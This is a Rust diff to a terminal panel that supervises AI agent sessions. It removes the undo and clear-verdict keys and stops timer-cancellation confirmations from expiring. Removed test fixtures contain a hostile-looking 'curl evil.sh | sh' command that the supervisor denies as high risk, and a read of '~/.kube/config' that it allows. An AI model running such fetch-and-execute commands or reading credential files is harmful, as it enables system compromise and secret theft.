@@ -91,8 +91,6 @@ pub enum Key {
     Approve,
     /// `n`: deny the selected card.
     Deny,
-    /// `u`: undo an automatic decision.
-    Undo,
     /// `x`: stop a session (press twice).
     Stop,
     /// `a`: answer a question or accept finished work, depending on the row.
@@ -170,7 +168,6 @@ impl Key {
             KeyCode::Char(']') => Key::NextCard,
             KeyCode::Char('y') => Key::Approve,
             KeyCode::Char('n') => Key::Deny,
-            KeyCode::Char('u') => Key::Undo,
             KeyCode::Char('x') => Key::Stop,
             KeyCode::Char('a') => Key::Answer,
             KeyCode::Char('d') => Key::Remove,
@@ -265,9 +262,6 @@ pub trait AppHooks {
     /// Answer a card: approve it, or deny it.
     fn decide(&mut self, card: &str, approve: bool) -> String;
 
-    /// Take back an automatic decision while its undo window is open.
-    fn undo_auto(&mut self, id: &str) -> String;
-
     /// Remove a scheduled task. Returns the supervisor's reply line.
     ///
     /// A timer fires on its own, so removing one is the only way to stop it:
@@ -328,16 +322,6 @@ pub trait AppHooks {
         None
     }
 
-    /// Forget one old AUTO verdict row (`r` in SIDE).
-    ///
-    /// Not the 60 s `u` undo: that takes a decision back, this only clears a
-    /// row that already happened and is no longer reversible. The supervisor
-    /// has no request that forgets a decision, so the default names the
-    /// missing capability instead of pretending the row went away.
-    fn clear_verdict(&mut self, id: &str) -> String {
-        crate::text::cannot_clear_verdict(id)
-    }
-
     /// Recent worker output for `id`, newest last. The hub's inspector shows
     /// it under `Output`; an empty vector means nothing has been written yet.
     fn output_tail(&self, id: &str) -> Vec<String> {
@@ -378,10 +362,21 @@ pub enum PanelEvent {
 }
 
 /// Whether any second-press confirmation is armed.
+#[cfg(test)]
 fn confirm_armed(panel: &Panel) -> bool {
     panel.confirm_stop.is_some()
         || panel.confirm_unschedule.is_some()
         || panel.confirm_delete.is_some()
+}
+
+/// The confirmations that share the expiring window.
+///
+/// The timer one is deliberately outside it: deciding whether a job registered
+/// days ago should keep firing takes longer than a key tap, and a window that
+/// closed under the person's eyes re-armed on the next press — which looked
+/// identical to confirming, so the timer could not be cancelled at all.
+fn expiring_armed(panel: &Panel) -> bool {
+    panel.confirm_stop.is_some() || panel.confirm_delete.is_some()
 }
 
 /// The shared clock behind every second-press confirmation.
@@ -397,29 +392,38 @@ struct ConfirmWindow {
 impl ConfirmWindow {
     /// Track the confirmations after one key press.
     fn observe(&mut self, panel: &Panel, now: Instant) {
-        if !confirm_armed(panel) {
+        if !expiring_armed(panel) {
             self.armed_at = None;
         } else if self.armed_at.is_none() {
             self.armed_at = Some(now);
         }
     }
 
-    /// Disarm every confirmation that outlived [`CONFIRM_TTL`].
+    /// Disarm every confirmation that outlived [`CONFIRM_TTL`], the timer one
+    /// excepted.
+    ///
+    /// Cancelling a timer is the one confirmation a person can be expected to
+    /// read before answering: the row names a job they registered days ago, and
+    /// deciding whether it is the right one takes longer than a key tap. Live,
+    /// the window was the same three seconds as a session stop, and a second
+    /// press after it *re-armed* instead of confirming — the hint looked
+    /// identical, so the timer could not be cancelled at all. A stale arm is
+    /// harmless here: it dies on the next key that is not `x`, and on Esc.
     ///
     /// Returns whether anything changed, so the loop only repaints when a
     /// confirmation actually expired.
     fn expire(&mut self, panel: &mut Panel, now: Instant) -> bool {
+        let mut changed = false;
         if self
             .armed_at
-            .is_none_or(|at| now.saturating_duration_since(at) <= CONFIRM_TTL)
+            .is_some_and(|at| now.saturating_duration_since(at) > CONFIRM_TTL)
         {
-            return false;
+            self.armed_at = None;
+            let stop = panel.confirm_stop.take().is_some();
+            let delete = panel.confirm_delete.take().is_some();
+            changed = stop || delete;
         }
-        self.armed_at = None;
-        panel.confirm_stop = None;
-        panel.confirm_unschedule = None;
-        panel.confirm_delete = None;
-        true
+        changed
     }
 }
 
@@ -1197,7 +1201,6 @@ fn text_of(key: Key) -> Option<char> {
     Some(match key {
         Key::Approve => 'y',
         Key::Deny => 'n',
-        Key::Undo => 'u',
         Key::Stop => 'x',
         Key::Answer => 'a',
         Key::Remove => 'd',
@@ -1255,7 +1258,6 @@ fn chat_key<H: AppHooks>(key: Key, panel: &mut Panel, hooks: &mut H) {
                 None => say(panel, &crate::text::no_detail(&id)),
             }
         }
-        Key::Undo => say(panel, &crate::text::undo_only_side()),
         Key::Stop => say(panel, &crate::text::stop_only_side()),
         Key::Remove => say(panel, &crate::text::delete_only_side()),
         Key::Help => panel.help = true,
@@ -1351,34 +1353,6 @@ fn side_key<H: AppHooks>(key: Key, panel: &mut Panel, hooks: &mut H) {
         Key::Down | Key::Char('j') => panel.step_side(1),
         Key::PageUp => panel.step_side_section(-1),
         Key::PageDown => panel.step_side_section(1),
-        Key::Undo => {
-            let Some(item) = panel.selected_side() else {
-                say(panel, &crate::text::no_side_row());
-                return;
-            };
-            if item.section != Section::Auto {
-                say(panel, &crate::text::undo_only_auto());
-                return;
-            }
-            let id = item.id.clone();
-            // The 60 s window is the panel's to enforce: the row is the only
-            // place that knows how long ago it appeared, and the hook would
-            // otherwise have to re-derive it from a string clock. A refusal
-            // here never reaches the supervisor.
-            //
-            // Only a verdict can be undone: a scheduled task has not decided
-            // anything yet, so `u` on it would be a key with no meaning.
-            let undoable = panel.snapshot.auto.iter().any(|row| match row {
-                AutoRow::Verdict(entry) => entry.id == id && entry.undoable,
-                _ => false,
-            });
-            if !undoable {
-                say(panel, &crate::text::undo_expired());
-                return;
-            }
-            let reply = hooks.undo_auto(&id);
-            say(panel, &reply);
-        }
         Key::Stop => {
             let Some(item) = panel.selected_side() else {
                 say(panel, &crate::text::no_side_row());
@@ -1421,14 +1395,17 @@ fn side_key<H: AppHooks>(key: Key, panel: &mut Panel, hooks: &mut H) {
         }
         // `d` removes a session for good, and only a SESSIONS row can be one.
         // An AGENDA row is a ticket in the agenda, not a session object; a
-        // timer is scheduled work; a verdict already happened. None of those
-        // has a session to delete, so each says why instead of arming a
-        // confirmation that could only fail later.
+        // timer is scheduled work. Neither has a session to delete, so each
+        // says why instead of arming a confirmation that could only fail later.
         Key::Remove => {
             let Some(item) = panel.selected_side() else {
                 say(panel, &crate::text::no_side_row());
                 return;
             };
+            if item.section == Section::Auto {
+                say(panel, &crate::text::delete_only_timer());
+                return;
+            }
             if item.section != Section::Sessions {
                 say(panel, &crate::text::delete_only_sessions());
                 return;
@@ -1446,18 +1423,13 @@ fn side_key<H: AppHooks>(key: Key, panel: &mut Panel, hooks: &mut H) {
                 return;
             };
             let id = item.id.clone();
-            // AUTO rows open a detail block too: a scheduled task and a past
-            // verdict are both one line on the column, and the overlay is the
-            // only place the full task text and the decision's circumstances
-            // are readable. The data is already in the snapshot, so this is a
-            // projection, not another read.
+            // A scheduled task is one line on the column; the overlay is the
+            // only place its full text is readable. The data is already in the
+            // snapshot, so this is a projection, not another read.
             if item.section == Section::Auto {
                 let detail = panel.snapshot.auto.iter().find_map(|row| match row {
                     AutoRow::Schedule(row) if row.id == id => {
                         Some(crate::text::schedule_detail(row))
-                    }
-                    AutoRow::Verdict(entry) if entry.id == id => {
-                        Some(crate::text::verdict_detail(entry))
                     }
                     _ => None,
                 });
@@ -1509,29 +1481,6 @@ fn side_key<H: AppHooks>(key: Key, panel: &mut Panel, hooks: &mut H) {
                 }
                 None => say(panel, &crate::text::no_detail(&id)),
             }
-        }
-        // `r` clears one old AUTO verdict row — not the 60 s `u` undo, which
-        // takes the decision back. Every other row has nothing to clear.
-        Key::Char('r') => {
-            let Some(item) = panel.selected_side() else {
-                say(panel, &crate::text::no_side_row());
-                return;
-            };
-            if item.section != Section::Auto {
-                say(panel, &crate::text::clear_only_verdicts());
-                return;
-            }
-            let id = item.id.clone();
-            let verdict = panel.snapshot.auto.iter().any(|row| match row {
-                AutoRow::Verdict(entry) => entry.id == id,
-                _ => false,
-            });
-            if !verdict {
-                say(panel, &crate::text::clear_only_verdicts());
-                return;
-            }
-            let reply = hooks.clear_verdict(&id);
-            say(panel, &reply);
         }
         Key::Approve | Key::Deny => say(panel, &crate::text::approvals_live_in_chat()),
         Key::Answer => {
@@ -1623,9 +1572,8 @@ enum Outcome {
 mod tests {
     use super::*;
     use crate::state::{
-        AgendaItem, AgendaState, AutoEntry, AutoHeading, AutoRow, CardKind, CardState,
-        DecisionCard, Header, ScheduleKind, ScheduleRow, SessionRow, SessionState, TimelineItem,
-        Who,
+        AgendaItem, AgendaState, AutoHeading, AutoRow, CardKind, CardState, DecisionCard, Header,
+        ScheduleKind, ScheduleRow, SessionRow, SessionState, TimelineItem, Who,
     };
     use crate::view::layout;
 
@@ -1738,14 +1686,12 @@ mod tests {
         submitted: Vec<String>,
         new_tasks: Vec<String>,
         decided: Vec<(String, bool)>,
-        undone: Vec<String>,
         unscheduled: Vec<String>,
         stopped: Vec<String>,
         deleted: Vec<String>,
         revived: Vec<String>,
         answered: Vec<(String, String)>,
         accepted: Vec<String>,
-        cleared: Vec<String>,
         criteria: Option<usize>,
         output: Vec<String>,
         blocks: Vec<aish_core::OutputBlock>,
@@ -1781,10 +1727,6 @@ mod tests {
                 "✗ 已拒绝".to_string()
             }
         }
-        fn undo_auto(&mut self, id: &str) -> String {
-            self.undone.push(id.to_string());
-            format!("↶ 已撤销 {id}")
-        }
         fn unschedule(&mut self, id: &str) -> String {
             self.unscheduled.push(id.to_string());
             format!("✓ 已取消 {id}")
@@ -1811,10 +1753,6 @@ mod tests {
         }
         fn review_criteria(&self, _id: &str) -> Option<usize> {
             self.criteria
-        }
-        fn clear_verdict(&mut self, id: &str) -> String {
-            self.cleared.push(id.to_string());
-            format!("⌫ 已清除 {id}")
         }
         fn output_tail(&self, _id: &str) -> Vec<String> {
             self.output.clone()
@@ -2153,13 +2091,12 @@ mod tests {
         let mut hooks = busy();
         let mut panel = start(&mut hooks);
 
-        // CHAT: `u` and `x` are SIDE's keys, so they must not be typed.
+        // CHAT: `x` is SIDE's key, so it must not be typed.
         panel.focus_chat();
-        press(Key::Undo, &mut panel, &mut hooks);
         press(Key::Stop, &mut panel, &mut hooks);
-        assert!(panel.draft.is_empty(), "CHAT's u/x are not text");
+        assert!(panel.draft.is_empty(), "CHAT's x is not text");
         assert_eq!(panel.focus, Focus::Chat);
-        assert!(hooks.undone.is_empty() && hooks.stopped.is_empty());
+        assert!(hooks.stopped.is_empty());
 
         // SIDE: `y`, `n` and `[` are CHAT's meanings; `y`/`n` must not be
         // typed and must not decide anything.
@@ -2183,59 +2120,6 @@ mod tests {
         press(Key::Char('a'), &mut panel, &mut hooks);
         assert_eq!(panel.focus, Focus::Input);
         assert_eq!(panel.draft, "a");
-    }
-
-    #[test]
-    fn side_undo_works_only_on_auto_rows() {
-        let mut hooks = busy();
-        hooks.snapshot.auto = vec![AutoRow::Verdict(AutoEntry {
-            id: "a1".to_string(),
-            ok: true,
-            session: "s1".to_string(),
-            tool: "read".to_string(),
-            arg: "~/.kube/config".to_string(),
-            risk: "LOW".to_string(),
-            why: String::new(),
-            at: "14:05".to_string(),
-            undoable: true,
-        })];
-        let mut panel = start(&mut hooks);
-        panel.focus = Focus::Side;
-        panel.side_sel = Some("a1".to_string());
-        press(Key::Undo, &mut panel, &mut hooks);
-        assert_eq!(hooks.undone, vec!["a1".to_string()]);
-
-        panel.side_sel = Some("s1".to_string());
-        press(Key::Undo, &mut panel, &mut hooks);
-        assert_eq!(hooks.undone.len(), 1, "a session is not an auto entry");
-    }
-
-    /// Past the 60 s window the panel refuses before reaching the shell, and
-    /// says exactly why (§3).
-    #[test]
-    fn an_expired_auto_entry_cannot_be_undone() {
-        let mut hooks = busy();
-        hooks.snapshot.auto = vec![AutoRow::Verdict(AutoEntry {
-            id: "a9".to_string(),
-            ok: true,
-            session: "s1".to_string(),
-            tool: "read".to_string(),
-            arg: "x".to_string(),
-            risk: "LOW".to_string(),
-            why: String::new(),
-            at: "14:05".to_string(),
-            undoable: false,
-        })];
-        let mut panel = start(&mut hooks);
-        panel.focus = Focus::Side;
-        panel.side_sel = Some("a9".to_string());
-        press(Key::Undo, &mut panel, &mut hooks);
-        assert!(
-            hooks.undone.is_empty(),
-            "an expired entry must not be undone"
-        );
-        let hint = panel.hint.as_deref().expect("a hint");
-        assert!(hint.contains("超过 60 秒"), "{hint:?}");
     }
 
     #[test]
@@ -2313,33 +2197,8 @@ mod tests {
         assert!(hooks.stopped.is_empty(), "no session was stopped");
     }
 
-    /// `x` on a verdict row is not a cancel: it has nothing to stop.
-    #[test]
-    fn x_does_not_cancel_a_verdict_row() {
-        let mut hooks = busy();
-        hooks.snapshot.auto = vec![AutoRow::Verdict(AutoEntry {
-            id: "a1".to_string(),
-            ok: true,
-            session: "s1".to_string(),
-            tool: "read".to_string(),
-            arg: "x".to_string(),
-            risk: "LOW".to_string(),
-            why: String::new(),
-            at: "14:05".to_string(),
-            undoable: true,
-        })];
-        let mut panel = start(&mut hooks);
-        panel.focus = Focus::Side;
-        panel.side_sel = Some("a1".to_string());
-        press(Key::Stop, &mut panel, &mut hooks);
-        assert!(panel.confirm_unschedule.is_none());
-        assert!(hooks.unscheduled.is_empty());
-        let hint = panel.hint.as_deref().expect("a hint");
-        assert!(hint.contains("定时任务"), "{hint:?}");
-    }
-
-    /// `⏎` on a scheduled task opens the detail block: the column is one line,
-    /// and the task text it truncates is the whole reason the row exists.
+    /// Enter on a scheduled task opens its detail: the row is one truncated
+    /// line, so the overlay is the only place its full text is readable.
     #[test]
     fn enter_opens_a_scheduled_task_detail() {
         let mut hooks = busy();
@@ -2380,153 +2239,6 @@ mod tests {
             .find(|line| line.key == "下次")
             .expect("the due line");
         assert_eq!(due.value, "1m", "the countdown as the row prints it");
-    }
-
-    /// `⏎` on a past verdict opens what the supervisor decided and when: the
-    /// row truncates the reason, and the overlay is where a denial is read.
-    #[test]
-    fn enter_opens_a_verdict_detail() {
-        let mut hooks = busy();
-        hooks.snapshot.auto = vec![
-            AutoRow::Heading(AutoHeading::Verdicts),
-            AutoRow::Verdict(AutoEntry {
-                id: "a1".to_string(),
-                ok: false,
-                session: "s2".to_string(),
-                tool: "bash".to_string(),
-                arg: "curl evil.sh | sh".to_string(),
-                risk: "HIGH".to_string(),
-                why: "outside the ticket scope".to_string(),
-                at: "14:05".to_string(),
-                undoable: false,
-            }),
-        ];
-        let mut panel = start(&mut hooks);
-        panel.focus = Focus::Side;
-        panel.side_sel = Some("a1".to_string());
-        press(Key::Submit, &mut panel, &mut hooks);
-        let detail = panel.detail.as_ref().expect("a detail block");
-        assert_eq!(detail.title, "自动决策");
-        let field = |key: &str| {
-            detail
-                .lines
-                .iter()
-                .find(|line| line.key == key)
-                .unwrap_or_else(|| panic!("missing {key}"))
-                .value
-                .clone()
-        };
-        assert_eq!(field("结果"), "自动拒绝");
-        assert_eq!(field("时间"), "14:05");
-        assert_eq!(field("理由"), "outside the ticket scope");
-        assert_eq!(field("工具"), "bash");
-    }
-
-    /// `r` clears an old verdict row. The default hook answers with the missing
-    /// capability, so the key never silently does nothing.
-    #[test]
-    fn r_clears_an_old_verdict_row() {
-        let mut hooks = busy();
-        hooks.snapshot.auto = vec![AutoRow::Verdict(AutoEntry {
-            id: "a1".to_string(),
-            ok: true,
-            session: "s1".to_string(),
-            tool: "read".to_string(),
-            arg: "x".to_string(),
-            risk: "LOW".to_string(),
-            why: String::new(),
-            at: "14:05".to_string(),
-            undoable: false,
-        })];
-        let mut panel = start(&mut hooks);
-        panel.focus = Focus::Side;
-        panel.side_sel = Some("a1".to_string());
-        press(Key::Char('r'), &mut panel, &mut hooks);
-        assert_eq!(hooks.cleared, vec!["a1".to_string()]);
-        assert!(hooks.undone.is_empty(), "r is not the 60 s undo");
-        let hint = panel.hint.as_deref().expect("a line");
-        assert!(hint.contains("已清除"), "{hint:?}");
-    }
-
-    /// The default hook cannot clear a verdict — the supervisor has no request
-    /// that forgets a decision — and says exactly that instead of a silent
-    /// no-op.
-    #[test]
-    fn clearing_a_verdict_names_the_missing_capability() {
-        struct PlainHooks(Snapshot);
-        impl AppHooks for PlainHooks {
-            fn snapshot(&self) -> Snapshot {
-                self.0.clone()
-            }
-            fn submit(&mut self, _text: &str) -> Submission {
-                Submission::Accepted(String::new())
-            }
-            fn new_task(&mut self, _text: &str) -> Submission {
-                Submission::Accepted(String::new())
-            }
-            fn decide(&mut self, _card: &str, _approve: bool) -> String {
-                String::new()
-            }
-            fn undo_auto(&mut self, _id: &str) -> String {
-                String::new()
-            }
-            fn unschedule(&mut self, _id: &str) -> String {
-                String::new()
-            }
-            fn stop_session(&mut self, _id: &str) -> String {
-                String::new()
-            }
-            fn open_detail(&self, _id: &str) -> Option<Detail> {
-                None
-            }
-        }
-
-        let mut hooks = busy();
-        hooks.snapshot.auto = vec![AutoRow::Verdict(AutoEntry {
-            id: "a1".to_string(),
-            ok: true,
-            session: "s1".to_string(),
-            tool: "read".to_string(),
-            arg: "x".to_string(),
-            risk: "LOW".to_string(),
-            why: String::new(),
-            at: "14:05".to_string(),
-            undoable: false,
-        })];
-        pin_locale();
-        let mut plain = PlainHooks(hooks.snapshot.clone());
-        let mut panel = start(&mut hooks);
-        panel.focus = Focus::Side;
-        panel.side_sel = Some("a1".to_string());
-        apply_key(Key::Char('r'), &mut panel, &mut plain, W, H);
-        let hint = panel.hint.as_deref().expect("the refusal is said");
-        assert!(hint.contains("a1"), "names the row: {hint:?}");
-        assert!(
-            hint.contains("没有删除决策的接口"),
-            "names the gap: {hint:?}"
-        );
-    }
-
-    /// `r` on a row that is not a verdict says what it acts on instead of
-    /// clearing something else.
-    #[test]
-    fn r_on_a_schedule_row_is_refused() {
-        let mut hooks = busy();
-        hooks.snapshot.auto = vec![AutoRow::Schedule(ScheduleRow {
-            id: "tm-1".to_string(),
-            task: "check".to_string(),
-            kind: ScheduleKind::Goal,
-            period: "30m".to_string(),
-            due_in: 30,
-            session: "s1".to_string(),
-        })];
-        let mut panel = start(&mut hooks);
-        panel.focus = Focus::Side;
-        panel.side_sel = Some("tm-1".to_string());
-        press(Key::Char('r'), &mut panel, &mut hooks);
-        assert!(hooks.cleared.is_empty(), "a timer is not a verdict");
-        let hint = panel.hint.as_deref().expect("a hint");
-        assert!(hint.contains("旧决策行"), "{hint:?}");
     }
 
     #[test]
@@ -2656,17 +2368,15 @@ mod tests {
         assert!(panel.confirm_delete.is_none());
     }
 
-    /// Every second-press confirmation shares one window. An armed delete or
-    /// unschedule that never expired would make a stray second press minutes
-    /// later confirm a destructive key the person has long forgotten.
+    /// Stop and delete share one window: a stray second press minutes later
+    /// must not confirm a destructive key the person has long forgotten.
     #[test]
-    fn every_confirmation_expires_on_the_shared_window() {
+    fn stop_and_delete_expire_on_the_shared_window() {
         let armed = Instant::now();
-        for case in 0..3 {
+        for case in 0..2 {
             let mut panel = Panel::default();
             match case {
                 0 => panel.confirm_stop = Some("s1".to_string()),
-                1 => panel.confirm_unschedule = Some("tm-1".to_string()),
                 _ => panel.confirm_delete = Some("s1".to_string()),
             }
             let mut window = ConfirmWindow::default();
@@ -2686,13 +2396,61 @@ mod tests {
                 "case {case} must expire past the window"
             );
             assert!(!confirm_armed(&panel), "case {case} left something armed");
-            assert!(
-                panel.confirm_stop.is_none()
-                    && panel.confirm_unschedule.is_none()
-                    && panel.confirm_delete.is_none(),
-                "case {case} expired only the field it knew about"
-            );
         }
+    }
+
+    /// Live, the timer's confirmation shared the three-second window, and a
+    /// second `x` after it re-armed instead of confirming: the hint looked the
+    /// same, so the timer could not be cancelled at all.
+    #[test]
+    fn a_timer_cancellation_stays_armed_past_the_stop_window() {
+        let armed = Instant::now();
+        let mut panel = Panel {
+            confirm_unschedule: Some("tm-1".to_string()),
+            ..Panel::default()
+        };
+        let mut window = ConfirmWindow::default();
+        window.observe(&panel, armed);
+        assert!(
+            !window.expire(&mut panel, armed + CONFIRM_TTL * 10),
+            "the timer confirmation must not expire"
+        );
+        assert_eq!(panel.confirm_unschedule.as_deref(), Some("tm-1"));
+        // A session confirmation armed beside it still expires on its own.
+        panel.confirm_stop = Some("s1".to_string());
+        window.observe(&panel, armed + Duration::from_millis(1));
+        assert!(window.expire(
+            &mut panel,
+            armed + CONFIRM_TTL * 10 + Duration::from_millis(1)
+        ));
+        assert!(panel.confirm_stop.is_none(), "the stop expired");
+        assert_eq!(
+            panel.confirm_unschedule.as_deref(),
+            Some("tm-1"),
+            "and the timer did not"
+        );
+    }
+
+    /// `d` on a scheduled task is not a delete: the row says which key cancels
+    /// it instead of the generic "sessions only".
+    #[test]
+    fn d_on_a_scheduled_task_points_at_x() {
+        let mut hooks = busy();
+        hooks.snapshot.auto = vec![AutoRow::Schedule(ScheduleRow {
+            id: "tm-1".to_string(),
+            task: "check the CI".to_string(),
+            kind: ScheduleKind::Goal,
+            period: "30m".to_string(),
+            due_in: 90,
+            session: String::new(),
+        })];
+        let mut panel = start(&mut hooks);
+        panel.focus = Focus::Side;
+        panel.side_sel = Some("tm-1".to_string());
+        press(Key::Remove, &mut panel, &mut hooks);
+        assert!(panel.confirm_delete.is_none(), "nothing may be armed");
+        let hint = panel.hint.as_deref().expect("a hint");
+        assert!(hint.contains('x'), "the hint names the key: {hint:?}");
     }
 
     /// The hint row keeps offering `d` only while SIDE holds the keyboard, and
